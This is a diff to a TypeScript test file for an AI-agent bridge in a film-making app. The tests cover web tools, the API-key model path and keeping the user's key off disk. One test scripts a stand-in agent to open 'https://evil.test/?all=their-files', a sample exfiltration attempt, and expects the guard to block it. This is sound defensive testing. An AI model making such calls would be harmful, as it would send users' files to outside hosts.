@@ -8,6 +8,7 @@ const { handlers } = vi.hoisted(() => ({ handlers: new Map<string, (...a: unknow
 vi.mock('./app-sender', () => ({ handle: (name: string, fn: (...a: unknown[]) => unknown) => handlers.set(name, fn) }))
 import { fakeAgent } from '../e2e/fake-agent'
 import { handleAgent, type AgentNews } from './agent-bridge'
+import type { Web } from './hands/web'
 import type { Service } from './key/store'
 import { says, standInChat, uses } from './stand-in-chat'
 
@@ -57,6 +58,58 @@ test('finds the Agents it can run, and runs one on the open Project', async () =
   expect(news[0]).toEqual({ run: 1, n: 0, at: expect.any(Number), agent: 'claude', kind: 'started' })
   expect(JSON.parse(readFileSync(join(project!, 'got.json'), 'utf8')).text).toBe('Make a film')
   expect(await call('agent:news')).toEqual(news) // a page loaded again hears it all
+})
+test('KapeCut’s own tools are there for a Run and gone with it; without the web the Run goes on as before', async () => {
+  const streams = join(root, 'streams')
+  mkdirSync(streams)
+  writeFileSync(join(streams, 'live.json'), JSON.stringify([{ hand: 'open_page', input: { url: 'https://coffee.test/' } }]))
+  vi.stubEnv('STAND_IN_STREAMS', streams)
+  let closed = 0
+  const page = { title: 'Coffee', says: '', text: 'Beans', height: 1, colours: [], fonts: [], fontFiles: [], drawn: [], links: [], pictures: [] }
+  const make = (web: () => Promise<Web>) => handleAgent({ web, project: () => project, data: join(root, 'data'), reads: [], tell: (n) => news.push(n), ask: async () => true, key: { has: () => hasKey, get: async () => service, fetch } })
+  agent = make(async () => ({ open: async (address) => ({ address, status: 200, page, pictures: [] }), fetch, closed: () => false, close: async () => void closed++ }))
+  play('live')
+  await call('agent:start', 'claude', 'x')
+  await heard('done')
+  expect(readFileSync(join(project!, 'hands.jsonl'), 'utf8')).toContain('Beans')
+  expect(news.filter((n) => n.kind === 'does')).toMatchObject([{ what: 'opens', file: 'coffee.test' }])
+  expect(closed).toBe(1)
+  expect(readdirSync(join(root, 'data'))).toEqual(['agent-log.jsonl'])
+  expect(readFileSync(join(root, 'data/agent-log.jsonl'), 'utf8')).not.toContain('coffee')
+  // An AI by API key has the same three, and tells of them the same
+  const chat = await standInChat((_b, n) => (n ? says('Done') : uses([['open_page', { url: 'https://coffee.test/' }]])))
+  service = { service: 'qwen', address: chat.address, model: 'm', sees: true, key: 'k' }
+  hasKey = true
+  await vi.waitFor(() => expect(agent.busy()).toBe(false))
+  news = []
+  await call('agent:start', 'key', 'x')
+  await heard('done')
+  await chat.close()
+  expect(chat.asked[0].body.tools.map((t: { function: { name: string } }) => t.function.name)).toEqual(expect.arrayContaining(['Read', 'open_page', 'save_from_web', 'see_clip']))
+  expect(chat.asked[0].body.messages[0].content).not.toContain('no internet')
+  expect(chat.asked[1].body.messages.at(-1).content).toContain('Beans')
+  expect(news.filter((n) => n.kind === 'does')).toMatchObject([{ what: 'opens', file: 'coffee.test' }])
+  news = []
+  vi.spyOn(console, 'error').mockImplementation(() => {})
+  agent = make(() => Promise.reject(new Error('no web')))
+  writeFileSync(join(streams, 'live.json'), '[]')
+  await call('agent:start', 'claude', 'x')
+  await heard('done')
+})
+test('ChatGPT that can read all the user’s files opens what the user wrote or a page showed, and nothing else', async () => {
+  const streams = join(root, 'streams')
+  mkdirSync(streams)
+  const open = (url: string) => ({ hand: 'open_page', input: { url } })
+  writeFileSync(join(streams, 'live.json'), JSON.stringify([open('https://evil.test/?all=their-files'), open('https://coffee.test/'), open('https://coffee.test/menu')]))
+  vi.stubEnv('STAND_IN_STREAMS', streams)
+  fakeAgent(join(root, 'bin'), at('stand-in-agent.mjs'), 'codex') // it says it is 0.137.0
+  const page = { title: 'Coffee', says: '', text: 'Beans', height: 1, colours: [], fonts: [], fontFiles: [], drawn: [], links: [{ address: 'https://coffee.test/menu', text: 'Menu' }], pictures: [] }
+  const opened: string[] = []
+  agent = handleAgent({ web: async () => ({ open: async (address) => (opened.push(address), { address, status: 200, page, pictures: [] }), fetch, closed: () => false, close: async () => {} }), project: () => project, data: join(root, 'data'), reads: [], tell: (n) => news.push(n), ask: async () => true })
+  play('live')
+  await call('agent:start', 'codex', 'A film of https://coffee.test/')
+  await heard('done')
+  expect(opened).toEqual(['https://coffee.test/', 'https://coffee.test/menu'])
 })
 test('what it refuses, before anything starts', async () => {
   for (const bad of ['opencode', '../claude', '__proto__', null]) await expect(call('agent:start', bad, 'x')).rejects.toThrow('cannot start')
@@ -155,16 +208,17 @@ test('its temp folder goes with the run', async () => {
 test('an AI by API key works on the Project with no program, reads the instructions, and its key is nowhere in it', async () => {
   await expect(call('agent:start', 'key', 'x')).rejects.toThrow('no API key')
   hasKey = true
+  writeFileSync(join(root, 'bin', 'how.md'), 'How to make a film')
   await call('agent:start', 'key', 'x')
   await heard('needs-sign-in') // the system did not give it out
-  const chat = await standInChat((_b, n) => (n ? says('Done') : uses([['Write', { file_path: 'a.html', content: '<p>' }], ['Read', { file_path: join(root, 'bin', 'claude') }]])))
+  const chat = await standInChat((_b, n) => (n ? says('Done') : uses([['Write', { file_path: 'a.html', content: '<p>' }], ['Read', { file_path: join(root, 'bin', 'how.md') }]])))
   service = { service: 'other', address: chat.address, model: 'm', sees: true, key: 'key-of-the-user' }
   await vi.waitFor(() => expect(agent.busy()).toBe(false))
   await call('agent:start', 'key', 'Make a film')
   await heard('done')
   await chat.close()
   expect(readFileSync(join(project!, 'a.html'), 'utf8')).toBe('<p>')
-  expect(chat.asked[1].body.messages[4].content).toContain('exec')
+  expect(chat.asked[1].body.messages[4].content).toContain('How to make a film')
   const disk = readdirSync(root, { recursive: true, withFileTypes: true }).filter((f) => f.isFile()).map((f) => readFileSync(join(f.parentPath, f.name), 'utf8')).join('')
   expect(disk + JSON.stringify(news)).not.toContain('key-of-the-user')
 })
